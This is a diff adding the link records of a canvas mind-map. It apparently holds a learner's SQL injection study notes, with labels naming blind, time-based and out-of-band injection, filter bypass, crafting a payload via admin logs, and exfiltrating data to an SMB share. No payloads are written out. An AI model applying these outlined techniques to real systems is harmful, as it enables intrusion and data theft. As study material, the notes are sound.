+      "label": "DB-ENUM"
+    },
+    {
+      "id": "80224ac68e68cc00",
+      "fromNode": "15c45ce06778e76d",
+      "fromSide": "bottom",
+      "toNode": "48c0b35760e638c2",
+      "toSide": "top"
+    },
+    {
+      "id": "448cad5370ed635c",
+      "fromNode": "48c0b35760e638c2",
+      "fromSide": "bottom",
+      "toNode": "35348ba90b354d3d",
+      "toSide": "top",
+      "label": "Same Injection work on Password but with different logic"
+    },
+    {
+      "id": "be91ed72af8096c2",
+      "fromNode": "9bed6e1022ebb23f",
+      "fromSide": "bottom",
+      "toNode": "2c1400eb7657d746",
+      "toSide": "top",
+      "label": "Example"
+    },
+    {
+      "id": "319a6d6aa27a0837",
+      "fromNode": "9bed6e1022ebb23f",
+      "fromSide": "right",
+      "toNode": "0f246ed53e4f08f6",
+      "toSide": "left",
+      "label": "Example"
+    },
+    {
+      "id": "0b5d36959ce6da1b",
+      "fromNode": "9bed6e1022ebb23f",
+      "fromSide": "bottom",
+      "toNode": "8d2470477f001779",
+      "toSide": "top",
+      "label": "Example"
+    },
+    {
+      "id": "9e10ecb9f67859d7",
+      "fromNode": "62b8a0c96e2d580c",
+      "fromSide": "right",
+      "toNode": "9bed6e1022ebb23f",
+      "toSide": "left",
+      "label": "Linked"
+    },
+    {
+      "id": "92909eba9b37a106",
+      "fromNode": "62b8a0c96e2d580c",
+      "fromSide": "bottom",
+      "toNode": "7d97c0abc7b973b3",
+      "toSide": "top",
+      "label": "Example"
+    },
+    {
+      "id": "ff2313218fa8ccc9",
+      "fromNode": "1f5a22d9ea85c9dd",
+      "fromSide": "bottom",
+      "toNode": "c7b9b3e7a80998ed",
+      "toSide": "top",
+      "label": "Blind-SQLi"
+    },
+    {
+      "id": "66152a91e784cf27",
+      "fromNode": "1f5a22d9ea85c9dd",
+      "fromSide": "bottom",
+      "toNode": "a4305d28f64f6a34",
+      "toSide": "top",
+      "label": "Out-Of-Band"
+    },
+    {
+      "id": "431a0befc87fba39",
+      "fromNode": "0f246ed53e4f08f6",
+      "fromSide": "bottom",
+      "toNode": "b2ae9f1d88bcfc78",
+      "toSide": "top"
+    },
+    {
+      "id": "74dfc58cf9dfa016",
+      "fromNode": "c7b9b3e7a80998ed",
+      "fromSide": "bottom",
+      "toNode": "2c73653d390e6fcd",
+      "toSide": "top",
+      "label": "Boolean-Based Blind SQLi"
+    },
+    {
+      "id": "56b584c12a80cab8",
+      "fromNode": "c7b9b3e7a80998ed",
+      "fromSide": "bottom",
+      "toNode": "6fd420af7b4a90a6",
+      "toSide": "top",
+      "label": "Time-Based Blind SQLi"
+    },
+    {
+      "id": "7e92a797e5eca021",
+      "fromNode": "c7b9b3e7a80998ed",
+      "fromSide": "left",
+      "toNode": "bf5a0c0752734c6a",
+      "toSide": "right",
+      "label": "No Visible\nError"
+    },
+    {
+      "id": "931543a6c8980fc5",
+      "fromNode": "a4305d28f64f6a34",
+      "fromSide": "bottom",
+      "toNode": "c2bf25f975911ed9",
+      "toSide": "top"
+    },
+    {
+      "id": "67a7238deef07cc8",
+      "fromNode": "9b00a0a0b02e3838",
+      "fromSide": "bottom",
+      "toNode": "5b20a931297265f9",
+      "toSide": "top"
+    },
+    {
+      "id": "b745311d846d70aa",
+      "fromNode": "8fb2181e26c34d4f",
+      "fromSide": "right",
+      "toNode": "097625983d1901a9",
+      "toSide": "left"
+    },
+    {
+      "id": "b03188fa8a26e925",
+      "fromNode": "9f76b8c0eaf87d29",
+      "fromSide": "right",
+      "toNode": "8fb2181e26c34d4f",
+      "toSide": "left"
+    },
+    {
+      "id": "5bd2ab25dd87471c",
+      "fromNode": "70d354c9deceb066",
+      "fromSide": "top",
+      "toNode": "2925b36be51d8ec6",
+      "toSide": "bottom",
+      "label": "Relational Vs Non-Relational Databases"
+    },
+    {
+      "id": "673148e6c6b0f897",
+      "fromNode": "70d354c9deceb066",
+      "fromSide": "bottom",
+      "toNode": "1a43bb16c65e895d",
+      "toSide": "top",
+      "label": "Tables?"
+    },
+    {
+      "id": "4fcb4497000fc9d0",
+      "fromNode": "70d354c9deceb066",
+      "fromSide": "right",
+      "toNode": "727dde47891a44ec",
+      "toSide": "left",
+      "label": "Some\nCmd's"
+    },
+    {
+      "id": "02874109db785f56",
+      "fromNode": "9f76b8c0eaf87d29",
+      "fromSide": "right",
+      "toNode": "70d354c9deceb066",
+      "toSide": "left"
+    },
+    {
+      "id": "4bf53e68f5a14753",
+      "fromNode": "58278625e544ccf1",
+      "fromSide": "right",
+      "toNode": "70d354c9deceb066",
+      "toSide": "left"
+    },
+    {
+      "id": "41d8d473d7c87375",
+      "fromNode": "9f76b8c0eaf87d29",
+      "fromSide": "bottom",
+      "toNode": "58278625e544ccf1",
+      "toSide": "top",
+      "label": "SQL Operate on This "
+    },
+    {
+      "id": "473f0a3a824e59d6",
+      "fromNode": "9f76b8c0eaf87d29",
+      "fromSide": "right",
+      "toNode": "f1c4815675dac270",
+      "toSide": "left",
+      "label": "Category?"
+    },
+    {
+      "id": "bd35dd38a1044591",
+      "fromNode": "9f76b8c0eaf87d29",
+      "fromSide": "left",
+      "toNode": "db641ab9c1442e23",
+      "toSide": "right",
+      "label": "Comments"
+    },
+    {
+      "id": "8168eee9df14f7a3",
+      "fromNode": "58278625e544ccf1",
+      "fromSide": "bottom",
+      "toNode": "84fc043d3821e7aa",
+      "toSide": "top",
+      "label": "schema?"
+    },
+    {
+      "id": "93fc56727070f0f2",
+      "fromNode": "14e280fa4f77a3d7",
+      "fromSide": "bottom",
+      "toNode": "b7228014c75e01f0",
+      "toSide": "top",
+      "label": "Functions"
+    },
+    {
+      "id": "d4ed892a92910159",
+      "fromNode": "727dde47891a44ec",
+      "fromSide": "bottom",
+      "toNode": "21af297e641536cc",
+      "toSide": "top",
+      "label": "Clause vs Operation"
+    },
+    {
+      "id": "96226e4b42dd4624",
+      "fromNode": "db641ab9c1442e23",
+      "fromSide": "top",
+      "toNode": "c384bb6e7d98ce07",
+      "toSide": "bottom",
+      "label": "Ref"
+    },
+    {
+      "id": "e29b2299fea338b3",
+      "fromNode": "fbd5d31ecf03d159",
+      "fromSide": "bottom",
+      "toNode": "26ec13f14f5e2d1e",
+      "toSide": "top"
+    },
+    {
+      "id": "13ff0bd1ecb45325",
+      "fromNode": "fbd5d31ecf03d159",
+      "fromSide": "left",
+      "toNode": "1bbeb6cc163ec767",
+      "toSide": "right"
+    },
+    {
+      "id": "dc30729ddf3e3461",
+      "fromNode": "84fc043d3821e7aa",
+      "fromSide": "left",
+      "toNode": "14e280fa4f77a3d7",
+      "toSide": "right",
+      "label": "INFORMATION\n_SCHEMA"
+    },
+    {
+      "id": "469260cb8a7e6e47",
+      "fromNode": "84fc043d3821e7aa",
+      "fromSide": "right",
+      "toNode": "2915099fe42a9f61",
+      "toSide": "left",
+      "label": "Example"
+    },
+    {
+      "id": "b7e6431c4524a36c",
+      "fromNode": "1a43bb16c65e895d",
+      "fromSide": "left",
+      "toNode": "c0e680c408a07a12",
+      "toSide": "right",
+      "label": "Column?"
+    },
+    {
+      "id": "7d18279e173f09f5",
+      "fromNode": "21af297e641536cc",
+      "fromSide": "bottom",
+      "toNode": "f92bdba8cd2b6f23",
+      "toSide": "top",
+      "label": "Example"
+    },
+    {
+      "id": "2cd37686eeb69760",
+      "fromNode": "fbd5d31ecf03d159",
+      "fromSide": "bottom",
+      "toNode": "cc5e5c2e63903760",
+      "toSide": "top"
+    },
+    {
+      "id": "04d258e3f97fdf3b",
+      "fromNode": "21af297e641536cc",
+      "fromSide": "left",
+      "toNode": "fbd5d31ecf03d159",
+      "toSide": "right",
+      "label": "Set\nOperation"
+    },
+    {
+      "id": "106cb3c0c48d87f8",
+      "fromNode": "1a43bb16c65e895d",
+      "fromSide": "right",
+      "toNode": "786db5787437eeb8",
+      "toSide": "left",
+      "label": "Rows?"
+    },
+    {
+      "id": "f53a0df93da5b4bf",
+      "fromNode": "c0f4f7f8e9cbb7c6",
+      "fromSide": "right",
+      "toNode": "754cf5425c92ae6f",
+      "toSide": "left"
+    },
+    {
+      "id": "b2ab7ce1a2c9eb91",
+      "fromNode": "dc720354d7fe5888",
+      "fromSide": "right",
+      "toNode": "f2905d4c86f014a1",
+      "toSide": "left"
+    },
+    {
+      "id": "eded001d90d1a5a2",
+      "fromNode": "a3dfda8e7e9f7e16",
+      "fromSide": "right",
+      "toNode": "da42453d3dcaa2ee",
+      "toSide": "top"
+    },
+    {
+      "id": "0cc9e50d4af54131",
+      "fromNode": "e3204a468a0bda96",
+      "fromSide": "right",
+      "toNode": "a3dfda8e7e9f7e16",
+      "toSide": "left"
+    },
+    {
+      "id": "bf73b5b2afaa436e",
+      "fromNode": "96dec3be5f028036",
+      "fromSide": "right",
+      "toNode": "62b283c568a3c683",
+      "toSide": "left"
+    },
+    {
+      "id": "a73e3ce5ec5655a7",
+      "fromNode": "618c7c826bd6571b",
+      "fromSide": "right",
+      "toNode": "5086c55ea0878bba",
+      "toSide": "left"
+    },
+    {
+      "id": "389a2df6ae1479e6",
+      "fromNode": "27173edce18da6d0",
+      "fromSide": "right",
+      "toNode": "e3204a468a0bda96",
+      "toSide": "left",
+      "label": "S1"
+    },
+    {
+      "id": "eae3ccdfd84c6047",
+      "fromNode": "27173edce18da6d0",
+      "fromSide": "right",
+      "toNode": "270d9f0a21ea52d6",
+      "toSide": "left",
+      "label": "S2"
+    },
+    {
+      "id": "8742515f28ac8438",
+      "fromNode": "27173edce18da6d0",
+      "fromSide": "right",
+      "toNode": "62dee2d99486f43b",
+      "toSide": "left",
+      "label": "S3"
+    },
+    {
+      "id": "6e945e3e559aa72a",
+      "fromNode": "27173edce18da6d0",
+      "fromSide": "right",
+      "toNode": "293d8b6f78feb70a",
+      "toSide": "left",
+      "label": "S4"
+    },
+    {
+      "id": "492928b1efd75069",
+      "fromNode": "270d9f0a21ea52d6",
+      "fromSide": "right",
+      "toNode": "da42453d3dcaa2ee",
+      "toSide": "left",
+      "label": "mysqli_connect"
+    },
+    {
+      "id": "6f6d4d3e8707c871",
+      "fromNode": "62dee2d99486f43b",
+      "fromSide": "right",
+      "toNode": "fb7b420e3b395cc7",
+      "toSide": "left",
+      "label": "Get Req\nmysqli_query"
+    },
+    {
+      "id": "e5a371f8d47f2020",
+      "fromNode": "c9eb26423c928a5e",
+      "fromSide": "right",
+      "toNode": "bfb443bb9921a4d9",
+      "toSide": "left",
+      "label": "User can add Books"
+    },
+    {
+      "id": "09e776ad5be89c1c",
+      "fromNode": "bfb443bb9921a4d9",
+      "fromSide": "bottom",
+      "toNode": "0ec454a10a93099a",
+      "toSide": "top",
+      "label": "Source Code"
+    },
+    {
+      "id": "fca4a5c74ba5fc73",
+      "fromNode": "bfb443bb9921a4d9",
+      "fromSide": "right",
+      "toNode": "934d3dd563313029",
+      "toSide": "left",
+      "label": "If attacker \nInput \nharmful\nquery?. \nInstead of SSN"
+    },
+    {
+      "id": "674360f30b07aa86",
+      "fromNode": "934d3dd563313029",
+      "fromSide": "right",
+      "toNode": "b648c6da0a3413dd",
+      "toSide": "left"
+    },
+    {
+      "id": "53d9be18a28d3f21",
+      "fromNode": "934d3dd563313029",
+      "fromSide": "right",
+      "toNode": "bb1a97b4ba067c9d",
+      "toSide": "left",
+      "label": "After Successful \nInjection"
+    },
+    {
+      "id": "bded48d01f30ccf9",
+      "fromNode": "293d8b6f78feb70a",
+      "fromSide": "right",
+      "toNode": "383a7868c60476a7",
+      "toSide": "left"
+    },
+    {
+      "id": "652ed5d21e303c7a",
+      "fromNode": "0ec454a10a93099a",
+      "fromSide": "right",
+      "toNode": "22615b84f09ad4d8",
+      "toSide": "left"
+    },
+    {
+      "id": "7f16be94196091a2",
+      "fromNode": "564ac48e797649ef",
+      "fromSide": "right",
+      "toNode": "8fbe151438f30c3e",
+      "toSide": "left",
+      "label": "Assume there are \nFilters like this "
+    },
+    {
+      "id": "b1b8a6b67e63bd5d",
+      "fromNode": "8fbe151438f30c3e",
+      "fromSide": "bottom",
+      "toNode": "021f563abee023a0",
+      "toSide": "top",
+      "label": "Filters"
+    },
+    {
+      "id": "80baaaf24fc6a958",
+      "fromNode": "d0b91fb7b4b1b827",
+      "fromSide": "bottom",
+      "toNode": "2f263103dc208a89",
+      "toSide": "top",
+      "label": "Defense"
+    },
+    {
+      "id": "45c701c954b8588c",
+      "fromNode": "6e30f423884d3e2b",
+      "fromSide": "right",
+      "toNode": "d0b91fb7b4b1b827",
+      "toSide": "left",
+      "label": "Replacing OR with \nequivalent value "
+    },
+    {
+      "id": "9ddcb822127e83d1",
+      "fromNode": "021f563abee023a0",
+      "fromSide": "bottom",
+      "toNode": "6e30f423884d3e2b",
+      "toSide": "top",
+      "label": "Didn't work"
+    },
+    {
+      "id": "375ac7e7f4b36463",
+      "fromNode": "e03b1783c12a6788",
+      "fromSide": "bottom",
+      "toNode": "b47320eb732e0a85",
+      "toSide": "top",
+      "label": "It work's"
+    },
+    {
+      "id": "18ae83f36295cd99",
+      "fromNode": "6e30f423884d3e2b",
+      "fromSide": "left",
+      "toNode": "e03b1783c12a6788",
+      "toSide": "right",
+      "label": "Bypass"
+    },
+    {
+      "id": "eb58c3ca9666942b",
+      "fromNode": "6e30f423884d3e2b",
+      "fromSide": "bottom",
+      "toNode": "dd3474dd161b9c53",
+      "toSide": "top"
+    },
+    {
+      "id": "d8af2d529e94004a",
+      "fromNode": "9ce7ef92e5820438",
+      "fromSide": "bottom",
+      "toNode": "b793c3d78002d508",
+      "toSide": "top",
+      "label": "Confirm Injeciton"
+    },
+    {
+      "id": "11c3bb4fd01b894a",
+      "fromNode": "4b578a6a71f854ec",
+      "fromSide": "bottom",
+      "toNode": "9ce7ef92e5820438",
+      "toSide": "top",
+      "label": "Test"
+    },
+    {
+      "id": "97d0b2894bbe805b",
+      "fromNode": "fce07a700106e842",
+      "fromSide": "right",
+      "toNode": "4b578a6a71f854ec",
+      "toSide": "left",
+      "label": "Admin Side\nLogs"
+    },
+    {
+      "id": "5729263cd90c4784",
+      "fromNode": "4d348afca11a36f3",
+      "fromSide": "right",
+      "toNode": "f233db12877067c8",
+      "toSide": "top",
+      "label": "Admin Loads Logs Page"
+    },
+    {
+      "id": "04958f921c2177ba",
+      "fromNode": "b793c3d78002d508",
+      "fromSide": "right",
+      "toNode": "4d348afca11a36f3",
+      "toSide": "left",
+      "label": "Craft Malicious Payload"
+    },
+    {
+      "id": "5c1793ca303c2e81",
+      "fromNode": "f233db12877067c8",
+      "fromSide": "bottom",
+      "toNode": "fafbf750292b9c2c",
+      "toSide": "top",
+      "label": "Sensitive Data"
+    },
+    {
+      "id": "e7b0e42d47c90d62",
+      "fromNode": "974eacd207744f44",
+      "fromSide": "right",
+      "toNode": "b36a4b37431bfb0f",
+      "toSide": "left",
+      "label": "After execute"
+    },
+    {
+      "id": "b7a8875fcf0cf134",
+      "fromNode": "f84145c8455c0a3e",
+      "fromSide": "bottom",
+      "toNode": "974eacd207744f44",
+      "toSide": "top"
+    },
+    {
+      "id": "4803ecd6113ad54d",
+      "fromNode": "4b92b1790bd39939",
+      "fromSide": "bottom",
+      "toNode": "9190b8925d7e4673",
+      "toSide": "top"
+    },
+    {
+      "id": "c750cdc5df44473a",
+      "fromNode": "ecdff705921bdc6b",
+      "fromSide": "right",
+      "toNode": "add6e5fbd5f9bdf4",
+      "toSide": "left",
+      "label": "Exfiltered \nData"
+    },
+    {
+      "id": "423613aa0e50d516",
+      "fromNode": "b36a4b37431bfb0f",
+      "fromSide": "bottom",
+      "toNode": "ecdff705921bdc6b",
+      "toSide": "top",
+      "label": "Create File on Our SMB share"
+    },
+    {
+      "id": "7529c1b7a7e5c14c",
+      "fromNode": "ad36c957af645f6b",
+      "fromSide": "bottom",
+      "toNode": "f84145c8455c0a3e",
+      "toSide": "top"
+    },
+    {
+      "id": "359ec570e99c9980",
+      "fromNode": "22615b84f09ad4d8",
+      "fromSide": "top",
+      "toNode": "06ce1de408eabd46",
+      "toSide": "bottom",
+      "label": "issue"
+    },
+    {
+      "id": "caf06ea910c23945",
+      "fromNode": "b648c6da0a3413dd",
+      "fromSide": "bottom",
+      "toNode": "9b404665ea394a78",
+      "toSide": "top",
+      "label": "Real Query"
+    },
+    {
+      "id": "11b9bdea81918c0c",
+      "fromNode": "9b404665ea394a78",
+      "fromSide": "right",
+      "toNode": "3aafbc3a0fe580d0",
+      "toSide": "left",
+      "fromEnd": "arrow",
+      "label": "+"
+    },
+    {
+      "id": "c32fb38cc0a72f83",
+      "fromNode": "9b404665ea394a78",
+      "fromSide": "bottom",
+      "toNode": "d177a1d9d279109a",
+      "toSide": "top",
+      "label": "Final Q"
+    },
+    {
+      "id": "9866d6cd3c6b7407",
+      "fromNode": "3aafbc3a0fe580d0",
+      "fromSide": "bottom",
+      "toNode": "d177a1d9d279109a",
+      "toSide": "top",
+      "label": "Final Q"
+    }
+  ]
+}
